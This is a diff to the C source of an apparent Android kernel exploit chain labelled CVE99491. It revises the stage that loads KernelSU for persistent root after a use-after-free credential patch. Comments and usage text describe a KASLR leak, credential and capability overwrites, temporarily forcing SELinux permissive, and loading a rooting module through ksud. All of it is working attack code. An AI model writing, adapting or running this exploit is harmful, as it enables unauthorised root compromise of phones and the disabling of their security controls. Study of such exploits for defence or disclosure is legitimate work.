@@ -50,12 +50,14 @@
  *    own setenforce write is allowed.  selinux_state and the adjacent
  *    sel_netport_hash are never written (the old selinux_state-6 store
  *    corrupted that list and could panic a later port-255 bind).
- * 6. KernelSU bootstrap: the parent patches android13-5.15_kernelsu.ko
- *    for this boot's slide into the run directory ksu-patched.ko (the
- *    child's fsuid 0 cannot create files there); the child loads it in
- *    the permissive window with finit_module, restores Enforcing
- *    immediately, runs ksud install and GRANT_ROOT.  su -c id then
- *    returns uid 0 in u:r:ksu:s0.
+ * 6. KernelSU handoff: the parent passes only the KASLR slide to the child
+ *    through ksu.cfg; the child runs the service-staged manager ksud as
+ *    `ksud late-load --kmi <kmi> --allow-shell`, letting ksud extract and
+ *    load its own embedded kernelsu.ko and install /data/adb.  The handoff
+ *    probes the late-load interface, retries through the /system/bin/lmkd
+ *    bind mount when needed, waits for kernelsu in /proc/modules and the
+ *    userspace install, stops the old manager process, and restores
+ *    Enforcing.  /system/bin/su -c id then returns uid 0.
  *
  * Every target is reached through the direct vals pointer, so the old
  * anchor search and the 24-byte evdev record chain are not needed.
@@ -1988,21 +1990,27 @@ static void unlink_warn(const char *path) {
 #define CHILD_HELLO 0x9941cce1U
 
 /*
- * The parent leaves ksu.cfg in the run directory with "inline <slide> <syms>"
+ * The parent leaves ksu.cfg in the run directory with "inline <slide>"
  * before releasing the child.  Everything after the credential patch
  * talks through files, so the log is redirected to ksu.out.
- * The permissive window was opened by the parent's AVC grant; the loader
- * only has to cover finit_module and then restore Enforcing.
+ * The permissive window was opened by the parent's AVC grant; the child
+ * runs the staged manager ksud late-load handoff and restores Enforcing.
  */
 static void ksu_child_stage(void) {
-    char cb[1024], mode[16] = "", syms[512] = "", ksm[16] = "";
+    char cb[256], tag[16] = "";
     unsigned long long slide = 0;
     int cf = open(g_cve99491_ksu_cfg, O_RDONLY | O_NOFOLLOW | O_CLOEXEC);
-    int n, rc, consumed = 0;
+    int n = -1, rc, consumed = 0;
 
     if (cf < 0)
         return;
-    n = (int)read(cf, cb, sizeof(cb) - 1);
+    {
+        struct stat cst;
+
+        if (fstat(cf, &cst) == 0 && S_ISREG(cst.st_mode) &&
+            cst.st_size > 0 && cst.st_size <= (off_t)(sizeof(cb) - 1))
+            n = (int)read(cf, cb, sizeof(cb) - 1);
+    }
     close(cf);
     if (unlink(g_cve99491_ksu_cfg) != 0 && errno != ENOENT)
         fprintf(stderr, "[-] child: unlink ksu.cfg errno=%d\n",
@@ -2010,8 +2018,9 @@ static void ksu_child_stage(void) {
     if (n <= 0)
         return;
     cb[n] = 0;
-    if (sscanf(cb, "%15s %llx %511s %15s %n", mode, &slide, syms, ksm,
-               &consumed) < 2)
+    if (sscanf(cb, "%15s %llx %n", tag, &slide, &consumed) < 2)
+        return;
+    if (strcmp(tag, "inline") != 0)
         return;
     if (consumed > 0) {
         while (cb[consumed] == ' ' || cb[consumed] == '\t' ||
@@ -2020,17 +2029,10 @@ static void ksu_child_stage(void) {
         if (cb[consumed] != 0)
             return;
     }
-    if (!ksm[0])
-        snprintf(ksm, sizeof ksm, "finit_module");
-    if (strcmp(ksm, "late-load") != 0 && strcmp(ksm, "finit_module") != 0)
-        return;
-    setenv("KSUD_MODE", ksm, 1);
-    if (!syms[0])
-        return;
     setvbuf(stdout, NULL, _IONBF, 0);
-    printf("KSU mode=%s slide=%#llx\n", ksm, slide);
+    printf("KSU mode=late-load slide=%#llx\n", slide);
     (void)fsync(1);
-    rc = ksu_boot_inline(slide, syms);
+    rc = ksu_boot_inline(slide);
     printf("KSU_DONE rc=%d\n", rc);
 }
 
@@ -2482,9 +2484,10 @@ static int rootserver_main(void) {
     return 0;
 }
 
-/* Final stage of the oracle child: run one diagnostic exec, prove the
- * in-process credential, restore Enforcing and serve root commands in this
- * same task (no exec, so the patched CapEff survives). */
+/* Final stage of the oracle child: run the KSU handoff when enabled, one
+ * diagnostic exec, prove the in-process credential, restore Enforcing and
+ * serve root commands in this same task (no exec, so the patched CapEff
+ * survives). */
 static void child_final_stage(void) {
     {
         int of = open(g_cve99491_ksu_out,
@@ -2628,8 +2631,8 @@ static void child_final_stage(void) {
         for (int i = 3; i < 64; i++)
             close(i);
     }
-    /* Restore Enforcing: with KSU disabled the reference's post-finit_module
-     * restore never runs.  fsuid is 0 and the AVC node is permissive, so the
+    /* Restore Enforcing: with KSU disabled the reference's post-load restore
+     * never runs.  fsuid is 0 and the AVC node is permissive, so the
      * owner-DAC open and the security:setenforce check stay allowed. */
     {
         int ef = open("/sys/fs/selinux/enforce", O_WRONLY);
@@ -3024,15 +3027,16 @@ static pid_t spawn_wait_child(int cpu, int *go_out, int *st_out) {
 
 static void usage(const char *p) {
     fprintf(stderr,
-        "usage: %s [--spray N] [--spread N MS] [--cpu SPEC] [--syms PATH]\n"
+        "usage: %s [--spray N] [--spread N MS] [--cpu SPEC]\n"
         "          [--patch-delay MS] [--avc-mode newest|allcand|percan|classic]\n"
         "          [--avc-schedule MODE:ROUNDS[:DELAY],...] [--avc-rounds N]\n"
-        "          [--avc-tries N] [--attempts N] [--ksud-mode finit_module|late-load]\n"
+        "          [--avc-tries N] [--attempts N]\n"
         "  Runs the full EXP chain: wacom OOB KASLR leak, kmem-trace cred\n"
         "  discovery, direct vals[] credential patch, AVC-setenforce grant,\n"
-        "  patched kernelsu.ko load, ksud install and GRANT_ROOT.\n"
-        "  Needs CVE99491_RUN_DIR plus the staged KSU inputs named by\n"
-        "  CVE99491_SYMS, CVE99491_KO and CVE99491_LIBKSUD (--syms overrides).\n",
+        "  then the staged manager ksud late-load handoff with --allow-shell\n"
+        "  and Enforcing restore.\n"
+        "  Needs CVE99491_RUN_DIR and the explicit KSU inputs CVE99491_LIBKSUD\n"
+        "  and CVE99491_PACKAGE.\n",
         p);
 }
 
@@ -3189,14 +3193,12 @@ int main(int argc, char **argv) {
     long spray_n = 4096, spread_ms = 300;
     long patch_delay_ms = 30;
     long avc_mode = 0;   /* 0=newest, 1=allcand, 2=percan, 3=classic */
-    long ksud_mode = 0;  /* 0=finit_module, 1=late-load */
     long attempts = 4;
     long avc_tries = 0;  /* 0=auto: newest 4, percan 2, hybrid 1 */
     struct avc_sched_entry { int mode; int delay_ms; };
     struct avc_sched_entry avc_sched[32];
     int avc_sched_n = 0;
     int cpu = 1;  /* bitmask; default CPU0 */
-    const char *syms = NULL;
 
     for (int i = 1; i < argc; i++) {
         if (!strcmp(argv[i], "--spray")) {
@@ -3222,13 +3224,6 @@ int main(int argc, char **argv) {
                 fprintf(stderr, "[-] invalid --cpu spec (e.g. 0-7, 0,2)\n");
                 return 2;
             }
-        } else if (!strcmp(argv[i], "--syms")) {
-            if (i + 1 >= argc || !argv[++i][0] ||
-                strlen(argv[i]) >= 480) {
-                fprintf(stderr, "[-] invalid --syms path\n");
-                return 2;
-            }
-            syms = argv[i];
         } else if (!strcmp(argv[i], "--patch-delay")) {
             if (i + 1 >= argc ||
                 parse_long_range(argv[++i], 0, 500,
@@ -3320,45 +3315,11 @@ int main(int argc, char **argv) {
                 fprintf(stderr, "[-] invalid --avc-tries (0..16)\n");
                 return 2;
             }
-        } else if (!strcmp(argv[i], "--ksud-mode")) {
-            char *m;
-
-            if (i + 1 >= argc) {
-                fprintf(stderr, "[-] missing --ksud-mode value\n");
-                return 2;
-            }
-            m = argv[++i];
-            if (!strcmp(m, "finit_module"))
-                ksud_mode = 0;
-            else if (!strcmp(m, "late-load"))
-                ksud_mode = 1;
-            else {
-                fprintf(stderr, "[-] invalid --ksud-mode\n");
-                return 2;
-            }
         } else {
             usage(argv[0]);
             return 2;
         }
     }
-
-#ifndef CVE99491_NO_KSU
-    if (syms == NULL || !syms[0])
-        syms = getenv("CVE99491_SYMS");
-    if (syms == NULL || syms[0] != '/' || strlen(syms) >= 480) {
-        fprintf(stderr, "[-] missing CVE99491_SYMS or --syms\n");
-        return 2;
-    }
-    {
-        struct stat sst;
-
-        if (lstat(syms, &sst) != 0 || !S_ISREG(sst.st_mode) ||
-            sst.st_size <= 0) {
-            fprintf(stderr, "[-] invalid --syms file\n");
-            return 2;
-        }
-    }
-#endif
 
     printf("[*] spray=%ld spread=%ldms\n", spray_n, spread_ms);
 
@@ -3578,9 +3539,9 @@ int main(int argc, char **argv) {
     R = live;
     printf("[+] live cred %#llx via euid oracle\n", R);
 
-    /* 5. Capabilities: two overlapping stores pin the bits finit_module
-     *    (CAP_SYS_MODULE), the enforce write (CAP_MAC_ADMIN) and the
-     *    /data/adb opens (CAP_DAC_OVERRIDE) need; a third store keeps
+    /* 5. Capabilities: two overlapping stores pin the bits the KSU
+     *    handoff needs (CAP_SYS_MODULE, the enforce write CAP_MAC_ADMIN
+     *    and the /data/adb opens CAP_DAC_OVERRIDE); a third store keeps
      *    them in cap_bset for exec'd ksud children.  Each store is an
      *    independent UAF fire, so the loop reads eff/bnd back from the
      *    child's /proc/self/status and re-fires only the missing parts.
@@ -3677,8 +3638,8 @@ int main(int argc, char **argv) {
     }
 
 #ifndef CVE99491_NO_KSU
-    /* 6. Hand the KSU stage its slide and symbol path; the command pipe
-     *    is dead after the domain move, so it is a file. */
+    /* 6. Hand the KSU stage only the KASLR slide; the command pipe is dead
+     *    after the domain move, so it is a file. */
     {
         int kf = open(g_cve99491_ksu_cfg,
                       O_CREAT | O_WRONLY | O_TRUNC | O_NOFOLLOW | O_CLOEXEC,
@@ -3689,18 +3650,29 @@ int main(int argc, char **argv) {
             fprintf(stderr, "[-] ksu.cfg open failed errno=%d\n", errno);
             cfg_bad = 1;
         } else {
-            char kb[512];
-            int kn = snprintf(kb, sizeof kb, "inline %#llx %s %s\n", slide,
-                              syms, ksud_mode ? "late-load" : "finit_module");
+            struct stat kst;
+            char kb[64];
+            int kn;
 
-            if (kn < 0 || (size_t)kn >= sizeof kb) {
-                fprintf(stderr, "[-] ksu.cfg entry too long (syms=%s)\n",
-                        syms);
-                cfg_bad = 1;
-            } else if (write(kf, kb, (size_t)kn) != kn) {
-                fprintf(stderr, "[-] ksu.cfg write failed errno=%d\n",
+            if (fstat(kf, &kst) != 0 || !S_ISREG(kst.st_mode)) {
+                fprintf(stderr, "[-] ksu.cfg is not a regular file errno=%d\n",
                         errno);
                 cfg_bad = 1;
+                kn = -1;
+            } else {
+                kn = snprintf(kb, sizeof kb, "inline %#llx\n", slide);
+            }
+            if (!cfg_bad) {
+                if (kn < 0 || (size_t)kn >= sizeof kb) {
+                    fprintf(stderr,
+                            "[-] ksu.cfg entry too long (slide=%#llx)\n",
+                            slide);
+                    cfg_bad = 1;
+                } else if (write(kf, kb, (size_t)kn) != kn) {
+                    fprintf(stderr, "[-] ksu.cfg write failed errno=%d\n",
+                            errno);
+                    cfg_bad = 1;
+                }
             }
             if (close(kf) != 0) {
                 fprintf(stderr, "[-] ksu.cfg close failed errno=%d\n",
@@ -3717,8 +3689,6 @@ int main(int argc, char **argv) {
             _exit(1);
         }
     }
-#else
-    (void)syms;
 #endif
 
     /* 7. AVC grant: fsuid 0 lets the child open the root-owned enforce
@@ -3737,11 +3707,6 @@ int main(int argc, char **argv) {
     uint64_t avc_pending[8];
     int avc_pending_n = 0;
 
-#ifndef CVE99491_NO_KSU
-    setenv("KSUD_MODE", ksud_mode ? "late-load" : "finit_module", 1);
-    if (ksu_preprepare_module(slide, syms) != 0)
-        printf("[-] module pre-patch failed\n");
-#endif
     if (avc_direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms) < 0) {
         fprintf(stderr, "[-] avc: fsuid zero write failed\n");
         if (go >= 0) {
@@ -4115,8 +4080,8 @@ int main(int argc, char **argv) {
     }
 
     /* 9. Wait (bounded) for the child's final shell proof to land.  The KSU
-     *    build runs finit_module + ksud install inside the child before it
-     *    opens cve99491.sh.out, so give it a larger window. */
+     *    build runs the staged manager ksud late-load handoff inside the
+     *    child before it opens cve99491.sh.out, so give it a larger window. */
     {
         int saw_final = 0;
 #ifdef CVE99491_NO_KSU
